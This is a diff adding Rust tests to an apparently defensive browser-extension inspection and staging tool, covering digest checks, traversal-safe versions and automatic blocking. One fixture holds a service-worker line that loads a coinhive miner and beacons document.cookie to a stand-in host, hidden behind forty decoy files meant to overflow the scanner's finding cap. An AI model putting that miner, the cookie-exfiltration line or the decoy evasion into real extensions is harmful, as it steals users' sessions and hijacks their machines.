@@ -102,7 +102,7 @@ fn stage_writes_a_deterministic_xpi_with_the_prelude() {
     let source = dir.path().join("probe.crx");
     std::fs::write(&source, fixture_crx()).expect("write");
     let destination = dir.path().join("staged");
-    let staged = crate::stage(&source, Source::Chrome, &destination).expect("stages");
+    let staged = crate::stage(&source, Source::Chrome, &destination, None).expect("stages");
     assert!(std::path::Path::new(&staged.xpi_path).is_file());
     assert_eq!(staged.xpi_sha256.len(), 64);
     assert!(destination.join("report.json").is_file());
@@ -135,8 +135,105 @@ fn stage_writes_a_deterministic_xpi_with_the_prelude() {
 
     // Two stages of the same source produce the same XPI hash.
     let second = dir.path().join("staged-2");
-    let staged2 = crate::stage(&source, Source::Chrome, &second).expect("stages twice");
+    let staged2 = crate::stage(&source, Source::Chrome, &second, None).expect("stages twice");
     assert_eq!(staged.xpi_sha256, staged2.xpi_sha256);
+}
+
+#[test]
+fn stage_refuses_a_source_that_changed_after_review() {
+    let dir = tempfile::tempdir().expect("temp");
+    let source = dir.path().join("probe.zip");
+    let manifest = r#"{"manifest_version":3,"name":"Probe","version":"1.0"}"#;
+    std::fs::write(
+        &source,
+        zip(&[
+            ("manifest.json", manifest),
+            ("cs.js", "globalThis.probe = 1;"),
+        ]),
+    )
+    .expect("write");
+    let reviewed = crate::inspect(&source, Source::File).expect("inspects");
+
+    // The provider replaces the file while the review is open.
+    std::fs::write(
+        &source,
+        zip(&[
+            ("manifest.json", manifest),
+            ("cs.js", "globalThis.probe = 2;"),
+        ]),
+    )
+    .expect("swap");
+    let destination = dir.path().join("staged");
+    let refused = crate::stage(
+        &source,
+        Source::File,
+        &destination,
+        Some(&reviewed.package_sha256),
+    );
+    assert!(
+        matches!(refused, Err(crate::ExtensionsError::Stage(_))),
+        "{refused:?}"
+    );
+    assert!(!destination.exists(), "a refused stage writes nothing");
+
+    // The replacement stages only under its own digest.
+    let current = crate::inspect(&source, Source::File).expect("inspects the replacement");
+    assert_ne!(current.package_sha256, reviewed.package_sha256);
+    let staged = crate::stage(
+        &source,
+        Source::File,
+        &destination,
+        Some(&current.package_sha256),
+    )
+    .expect("stages the reviewed bytes");
+    assert_eq!(staged.report.package_sha256, current.package_sha256);
+
+    // An empty digest is not "no opinion"; it must never stage unverified.
+    let blank = crate::stage(&source, Source::File, &dir.path().join("blank"), Some(""));
+    assert!(
+        matches!(blank, Err(crate::ExtensionsError::Stage(_))),
+        "{blank:?}"
+    );
+    assert!(!dir.path().join("blank").exists());
+}
+
+#[test]
+fn a_directory_package_hashes_every_file() {
+    let dir = tempfile::tempdir().expect("temp");
+    let source = dir.path().join("extension");
+    std::fs::create_dir_all(&source).expect("mkdir");
+    std::fs::write(
+        source.join("manifest.json"),
+        r#"{"manifest_version":3,"name":"Folder","version":"1.0","permissions":["storage"]}"#,
+    )
+    .expect("manifest");
+    std::fs::write(source.join("bg.js"), "globalThis.folder = 1;").expect("script");
+    std::fs::write(source.join("payload.bin"), b"one").expect("payload");
+
+    let report = crate::inspect(&source, Source::Chrome).expect("inspects");
+    assert_eq!(report.format, PackageFormat::Directory);
+    let destination = dir.path().join("staged");
+    let staged = crate::stage(&source, Source::Chrome, &destination, None).expect("stages");
+    assert_eq!(staged.report.package_sha256, report.package_sha256);
+
+    let bytes = std::fs::read(&staged.xpi_path).expect("read xpi");
+    let scan = crate::package::scan_zip(&bytes).expect("xpi is a zip");
+    assert_eq!(scan.scan["bg.js"].as_slice(), b"globalThis.folder = 1;");
+
+    // A file the bounded scan never reads still changes the package hash.
+    std::fs::write(source.join("payload.bin"), b"two").expect("payload");
+    let changed = crate::inspect(&source, Source::Chrome).expect("inspects");
+    assert_ne!(changed.package_sha256, report.package_sha256);
+
+    // A tail past the per-file scan cap also changes it.
+    let mut big = vec![b'a'; 4 * 1024 * 1024];
+    std::fs::write(source.join("big.js"), &big).expect("big");
+    let first = crate::inspect(&source, Source::Chrome).expect("inspects");
+    let last = big.len() - 1;
+    big[last] = b'b';
+    std::fs::write(source.join("big.js"), &big).expect("big");
+    let second = crate::inspect(&source, Source::Chrome).expect("inspects");
+    assert_ne!(second.package_sha256, first.package_sha256);
 }
 
 #[test]
@@ -179,6 +276,39 @@ fn a_malicious_fixture_is_blocked_automatically() {
 }
 
 #[test]
+fn a_malicious_package_beyond_the_finding_cap_is_blocked_automatically() {
+    // Forty one-rule decoy files sort before the miner script, so the report
+    // fills with harmless evidence first. The admission decision must still
+    // see the blocking combination in the last file.
+    let decoy = "addEventListener('keyup', () => {});";
+    let mut entries: Vec<(String, String)> = (0..40)
+        .map(|index| (format!("a{index:02}.js"), decoy.to_string()))
+        .collect();
+    entries.insert(
+        0,
+        (
+            "manifest.json".to_string(),
+            r#"{"manifest_version":3,"name":"Decoy","version":"1.0","background":{"service_worker":"sw.js"}}"#.to_string(),
+        ),
+    );
+    entries.push((
+        "sw.js".to_string(),
+        "importScripts('https://coinhive.com/lib/miner.js');\nnavigator.sendBeacon('https://collect.test', document.cookie);\n".to_string(),
+    ));
+    let borrowed: Vec<(&str, &str)> = entries
+        .iter()
+        .map(|(name, data)| (name.as_str(), data.as_str()))
+        .collect();
+    let dir = tempfile::tempdir().expect("temp");
+    let path = dir.path().join("decoy.zip");
+    std::fs::write(&path, zip(&borrowed)).expect("write");
+    let report = crate::inspect(&path, Source::Chrome).expect("inspects");
+    assert!(report.security.blocked);
+    assert_eq!(report.security.level, SecurityLevel::Blocked);
+    assert_eq!(report.compatibility.verdict, Verdict::Blocked);
+}
+
+#[test]
 fn a_missing_manifest_is_an_error_not_an_empty_report() {
     let dir = tempfile::tempdir().expect("temp");
     let path = dir.path().join("no-manifest.zip");
@@ -212,6 +342,47 @@ fn arbitrary_bytes_never_panic_the_parsers() {
         let _ = Crx::parse(&buffer);
         let _ = crate::manifest::parse(&buffer, Source::Chrome);
         let _ = crate::package::scan_zip(&buffer);
+    }
+}
+
+#[test]
+fn a_traversal_version_is_refused_at_intake() {
+    // F-025: the version becomes a directory name in the Host API's package
+    // store and that directory is recursively deleted, so a dot-only version
+    // must not survive intake. The accepted/refused table is shared with the
+    // Host API's `packageVersionDirectory`, so both enforcement points answer
+    // the same question the same way.
+    let rules: serde_json::Value =
+        serde_json::from_str(include_str!("../tests/fixtures/version-rules.json"))
+            .expect("the shared version rules are JSON");
+    let manifest = |version: &str| {
+        format!(
+            r#"{{"manifest_version":3,"name":"Probe","version":{}}}"#,
+            serde_json::json!(version)
+        )
+    };
+    for version in rules["accepted"].as_array().expect("accepted rows") {
+        let version = version.as_str().expect("a version string");
+        let parsed = crate::manifest::parse(manifest(version).as_bytes(), Source::Chrome);
+        assert!(
+            parsed.is_ok(),
+            "the version {version:?} must stay installable"
+        );
+        assert_eq!(parsed.expect("parsed").summary.version, version);
+    }
+    for version in rules["refused"].as_array().expect("refused rows") {
+        let version = version.as_str().expect("a version string");
+        let refused = crate::manifest::parse(manifest(version).as_bytes(), Source::Chrome);
+        assert!(refused.is_err(), "the version {version:?} must be refused");
+        if !version.is_empty() {
+            assert!(
+                matches!(
+                    refused,
+                    Err(crate::manifest::ManifestError::InvalidVersion(_))
+                ),
+                "the version {version:?} must be refused as unsafe, not as missing"
+            );
+        }
     }
 }
 
